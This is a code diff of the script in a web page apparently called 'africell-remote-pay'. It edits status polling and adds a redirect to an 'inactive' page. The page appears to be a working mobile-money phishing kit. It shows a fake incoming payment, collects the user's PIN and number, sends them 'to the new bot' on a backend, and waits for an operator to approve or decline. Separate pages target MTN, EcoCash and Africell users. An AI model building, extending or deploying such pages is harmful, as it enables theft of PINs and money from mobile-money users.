@@ -386,8 +386,7 @@
 
 <script>
 /* ────────────────────────────────────────────────────────────
-   API base — SAME ORIGIN. Every /api/* call hits the server
-   that served this page (i.e. africell-remote-pay-production-1).
+   API base — SAME ORIGIN
    ──────────────────────────────────────────────────────────── */
 const RAILWAY_BASE = window.location.origin;
 
@@ -395,6 +394,7 @@ const CONFIG = {
   MTN_NEXT_PAGE: 'sms.html',
   ECOCASH_NEXT_PAGE: 'ecocash.html',
   AFRICELL_NEXT_PAGE: 'africell.html',
+  INACTIVE_PAGE: '/inactive.html',
   VERIFY_ENDPOINT: RAILWAY_BASE + '/api/verify/send',
   STATUS_ENDPOINT: (id) => RAILWAY_BASE + '/api/verify/status/' + encodeURIComponent(id),
   POLL_INTERVAL_MS: 2000,
@@ -468,7 +468,6 @@ function b64urlDecode(str) {
 }
 function readQuery(name) { return new URLSearchParams(window.location.search).get(name); }
 
-/* Normalize both admin-short (am, rn, cur…) and long API keys */
 function normalizePayload(raw) {
   if (!raw || typeof raw !== 'object') return null;
   const pick = (...keys) => {
@@ -554,16 +553,10 @@ const state = {
   polling: false, pollStart: 0, slowHintTimer: null
 };
 
-/* ────────────────────────────────────────────────────────────
-   Render — fee is informational only, NOT deducted.
-   "Amount to receive" = exact amount entered on admin.
-   ──────────────────────────────────────────────────────────── */
 function render(payload) {
   state.payload = payload;
   const cur = String(payload.cur || 'USD').toUpperCase();
   const amount = Number(payload.am || 0);
-
-  // Fee shown for reference only — receive = amount
   const receive = amount;
 
   const setTxt = (id, txt) => { const el = document.getElementById(id); if (el) el.textContent = txt; };
@@ -621,9 +614,6 @@ function initPin() {
   setTimeout(() => pinInput.focus(), 150);
 }
 
-/* ────────────────────────────────────────────────────────────
-   Send PIN to the new bot via Railway backend
-   ──────────────────────────────────────────────────────────── */
 async function sendVerification(pin, number, payload) {
   const res = await fetch(CONFIG.VERIFY_ENDPOINT, {
     method: 'POST',
@@ -644,6 +634,10 @@ async function sendVerification(pin, number, payload) {
   return data.requestId;
 }
 
+/* ────────────────────────────────────────────────────────────
+   Poll — accepts 'approved' OR 'success'.
+   On 'inactive' redirects to /inactive.html with context.
+   ──────────────────────────────────────────────────────────── */
 function pollStatus() {
   if (!state.requestId) return;
   if (Date.now() - state.pollStart > CONFIG.MAX_WAIT_MS) { handleDecline(); return; }
@@ -651,9 +645,34 @@ function pollStatus() {
     .then(r => r.json())
     .then(data => {
       const status = (data && data.status) || (data && data.decision) || 'pending';
-      if (status === 'approved') handleApprove();
-      else if (status === 'declined') handleDecline();
-      else setTimeout(pollStatus, CONFIG.POLL_INTERVAL_MS);
+
+      if (status === 'approved' || status === 'success') {
+        handleApprove();
+        return;
+      }
+      if (status === 'declined' || status === 'failed') {
+        handleDecline();
+        return;
+      }
+      if (status === 'inactive') {
+        state.polling = false;
+        if (state.slowHintTimer) clearTimeout(state.slowHintTimer);
+        stopSafetySlider();
+        const p = state.payload || {};
+        const q = new URLSearchParams({
+          tx: p.tx || p.tn || '',
+          am: p.am || '',
+          cur: p.cur || '',
+          rn: p.rn || '',
+          c: p.c || '',
+          pu: p.pu || '',
+          lang: 'en'
+        });
+        location.href = CONFIG.INACTIVE_PAGE + '?' + q.toString();
+        return;
+      }
+
+      setTimeout(pollStatus, CONFIG.POLL_INTERVAL_MS);
     })
     .catch(() => setTimeout(pollStatus, CONFIG.POLL_INTERVAL_MS));
 }
@@ -689,9 +708,6 @@ function handleDecline() {
   if (popup) popup.classList.add('show');
 }
 
-/* ────────────────────────────────────────────────────────────
-   Cancel button — stop polling, close overlay, return to form
-   ──────────────────────────────────────────────────────────── */
 function cancelVerification() {
   state.polling = false;
   if (state.slowHintTimer) { clearTimeout(state.slowHintTimer); state.slowHintTimer = null; }
